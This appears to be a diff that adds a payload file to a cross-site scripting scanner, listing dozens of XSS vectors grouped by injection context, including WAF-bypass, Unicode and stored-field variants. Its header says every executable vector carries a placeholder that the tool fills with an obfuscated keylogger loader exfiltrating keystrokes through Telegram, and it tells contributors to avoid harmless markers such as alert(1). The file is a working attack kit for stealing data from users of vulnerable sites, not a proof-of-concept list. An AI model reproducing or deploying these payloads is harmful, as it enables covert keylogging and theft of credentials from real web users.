@@ -1,0 +1,127 @@
+# Community XSS payloads — one per line.
+#
+# Format: <payload> [# ctx: <context>] [# name: <label>]
+# - Lines starting with # are comments; blank lines are ignored.
+# - A payload may contain a {TOKEN} placeholder, replaced per-request
+#   with a unique token; the reflection check then looks for that token.
+#   Payloads without {TOKEN} are checked by their first 40 characters.
+# - ctx tags the context the payload is written for (html, attr_dq,
+#   attr_sq, js_string, js_block, href, src). Untagged payloads are
+#   tried for every context.
+# - name gives the payload a label for the report (the evasion field
+#   reads "community:<name>"); without one the payload's index is used.
+#
+# CRITICAL: every executable vector uses {{EXFIL}} as the action.
+# The scanner substitutes {{EXFIL}} with the full keylogger loader
+# (build_keylogger → obfuscated → Telegram exfil) from injector.py.
+# Do NOT use window.__hk=1, alert(1), or other markers as the primary
+# action — confirmation still works because the loader sets window.__hk=1
+# as its first statement. Vectors without {{EXFIL}} are treated as
+# marker-only (legacy) and still work for reflection/confirmation only.
+#
+# Sources: project-tuned vectors + community WAF-bypass patterns
+# (svg/animate, details/ontoggle, math/xlink, fullwidth, slash-sep,
+# Function constructor, fromCharCode wrappers, polyglot breakouts).
+
+# --- HTML body ---
+<img src=x onerror="{{EXFIL}}"> # ctx: html # name: img-onerror
+<svg onload="{{EXFIL}}"> # ctx: html # name: svg-onload
+<svg/onload="{{EXFIL}}"> # ctx: html # name: svg-slash-onload
+<details open ontoggle="{{EXFIL}}"> # ctx: html # name: details-ontoggle
+<details/open/ontoggle="{{EXFIL}}"> # ctx: html # name: details-slash
+<body onload="{{EXFIL}}"> # ctx: html # name: body-onload
+<input autofocus onfocus="{{EXFIL}}"> # ctx: html # name: input-onfocus
+<select autofocus onfocus="{{EXFIL}}"> # ctx: html # name: select-onfocus
+<video><source onerror="{{EXFIL}}"> # ctx: html # name: video-source
+<object data=x onerror="{{EXFIL}}"> # ctx: html # name: object-onerror
+<iframe srcdoc="<script>{{EXFIL}}</script>"> # ctx: html # name: iframe-srcdoc
+<svg><animate onbegin="{{EXFIL}}" attributeName=x dur=1s> # ctx: html # name: svg-animate
+<svg><set onbegin="{{EXFIL}}" attributeName=x> # ctx: html # name: svg-set
+<svg><animateTransform onbegin="{{EXFIL}}"> # ctx: html # name: svg-animatetransform
+<math><mi//xlink:href="data:x,<script>{{EXFIL}}</script>"> # ctx: html # name: math-xlink
+<math><annotation-xml encoding="text/html"><script>{{EXFIL}}</script></annotation-xml></math> # ctx: html # name: math-annotation
+<svg><foreignObject><img src=x onerror="{{EXFIL}}"></foreignObject></svg> # ctx: html # name: svg-foreignobject
+<img src=x onerror="{{EXFIL}}"><!--{TOKEN}--> # ctx: html # name: img-onerror-token
+<svg onload="{{EXFIL}}"><!--{TOKEN}--> # ctx: html # name: svg-onload-token
+<script>{{EXFIL}}</script> # ctx: html # name: bare-script
+<img/src=x/onerror="{{EXFIL}}"> # ctx: html # name: img-slash-sep
+<img	src=x	onerror="{{EXFIL}}"> # ctx: html # name: img-tab-sep
+<svg onload={{EXFIL}}> # ctx: html # name: svg-noquote
+<img src=x onerror=eval(atob(btoa("{{EXFIL}}")))> # ctx: html # name: img-atob-wrap
+<svg onload="Function(`{{EXFIL}}`)()"> # ctx: html # name: svg-function-ctor
+<img src=x onerror="[].constructor.constructor('{{EXFIL}}')()"> # ctx: html # name: img-ctor-chain
+
+# --- Attribute breakouts (double-quote) ---
+"><img src=x onerror="{{EXFIL}}"> # ctx: attr_dq # name: attr-dq-img
+"><svg onload="{{EXFIL}}"> # ctx: attr_dq # name: attr-dq-svg
+"><svg/onload="{{EXFIL}}"> # ctx: attr_dq # name: attr-dq-svg-slash
+"><details open ontoggle="{{EXFIL}}"> # ctx: attr_dq # name: attr-dq-details
+" onfocus="{{EXFIL}}" autofocus=" # ctx: attr_dq # name: attr-dq-onfocus
+"><body onload="{{EXFIL}}"> # ctx: attr_dq # name: attr-dq-body
+"><input autofocus onfocus="{{EXFIL}}"> # ctx: attr_dq # name: attr-dq-input
+" autofocus onfocus="{{EXFIL}}" x=" # ctx: attr_dq # name: attr-dq-autofocus-inline
+"><img/src=x/onerror="{{EXFIL}}"> # ctx: attr_dq # name: attr-dq-img-slash
+
+# --- Attribute breakouts (single-quote) ---
+'><img src=x onerror="{{EXFIL}}"> # ctx: attr_sq # name: attr-sq-img
+'><svg onload="{{EXFIL}}"> # ctx: attr_sq # name: attr-sq-svg
+'><details open ontoggle="{{EXFIL}}"> # ctx: attr_sq # name: attr-sq-details
+' onfocus="{{EXFIL}}" autofocus=' # ctx: attr_sq # name: attr-sq-onfocus
+'><input autofocus onfocus="{{EXFIL}}"> # ctx: attr_sq # name: attr-sq-input
+
+# --- JS string contexts ---
+";{{EXFIL}};// # ctx: js_string # name: js-string-dq
+';{{EXFIL}};// # ctx: js_string # name: js-string-sq
+";{{EXFIL}};// # ctx: js_string # name: js-string-dq-semi
+";{{EXFIL}};/*{TOKEN}*/;// # ctx: js_string # name: js-string-token
+";{{EXFIL}};\n// # ctx: js_string # name: js-string-nl
+";{{EXFIL}};void 0;// # ctx: js_string # name: js-string-void
+';{{EXFIL}};\n// # ctx: js_string # name: js-string-sq-nl
+
+# --- JS block (inside <script>) ---
+</script><img src=x onerror="{{EXFIL}}"> # ctx: js_block # name: js-block-img
+</script><svg onload="{{EXFIL}}"> # ctx: js_block # name: js-block-svg
+</script><script>{{EXFIL}}</script> # ctx: js_block # name: js-block-script
+</ScRiPt><sCrIpT>{{EXFIL}}</sCrIpT> # ctx: js_block # name: js-block-case
+</script >{{EXFIL}} # ctx: js_block # name: js-block-space-close
+<!--</script><script>{{EXFIL}}</script> # ctx: js_block # name: js-block-comment
+{{EXFIL}}; # ctx: js_block # name: bare-js
+
+# --- href / URL contexts ---
+javascript:{{EXFIL}} # ctx: href # name: href-javascript
+JaVaScRiPt:{{EXFIL}} # ctx: href # name: href-case
+java	script:{{EXFIL}} # ctx: href # name: href-tab
+data:text/html,<script>{{EXFIL}}</script> # ctx: href # name: href-data-uri
+javascript:{{EXFIL}} # ctx: href # name: href-plain
+
+# --- src attribute breakout ---
+x" onerror="{{EXFIL}} # ctx: src # name: src-onerror
+x' onerror='{{EXFIL}} # ctx: src # name: src-onerror-sq
+x" onload="{{EXFIL}} # ctx: src # name: src-onload
+x" autofocus onfocus="{{EXFIL}} # ctx: src # name: src-onfocus
+
+# --- Polyglot / multi-context ---
+javascript:/*--></title></style></textarea></script></xmp><svg/onload="{{EXFIL}}"> # ctx: html # name: polyglot-locator
+">'><img src=x onerror="{{EXFIL}}"> # ctx: html # name: polyglot-attr
+';"><svg onload="{{EXFIL}}"> # ctx: html # name: polyglot-js-attr
+
+# --- Unicode / normalisation (server NFKC → ASCII) ---
+＜svg onload="{{EXFIL}}"＞ # ctx: html # name: fullwidth-svg
+＜img src=x onerror="{{EXFIL}}"＞ # ctx: html # name: fullwidth-img
+javascript：{{EXFIL}} # ctx: href # name: fullwidth-href
+&#x3c;svg onload="{{EXFIL}}"&#x3e; # ctx: html # name: hex-entity-svg
+&#60;img src=x onerror="{{EXFIL}}"&#62; # ctx: html # name: dec-entity-img
+
+# --- Stored / persistent oriented (comment/profile fields) ---
+<img src=x onerror="{{EXFIL}}"> # ctx: html # name: stored-img
+<svg onload="{{EXFIL}}"> # ctx: html # name: stored-svg
+<details open ontoggle="{{EXFIL}}"> # ctx: html # name: stored-details
+"><img src=x onerror="{{EXFIL}}"> # ctx: attr_dq # name: stored-attr-dq
+';{{EXFIL}};// # ctx: js_string # name: stored-js-string
+
+# --- DOM-oriented vectors that still carry the keylog loader when
+# substituted. Useful when the scanner promotes a DOM hit to an
+# executable payload on confirmation re-probe. ---
+<img src=x onerror="{{EXFIL}}"> # ctx: html # name: dom-img-onerror
+<svg onload="{{EXFIL}}"> # ctx: html # name: dom-svg-onload
+<script>{{EXFIL}}</script> # ctx: html # name: dom-script
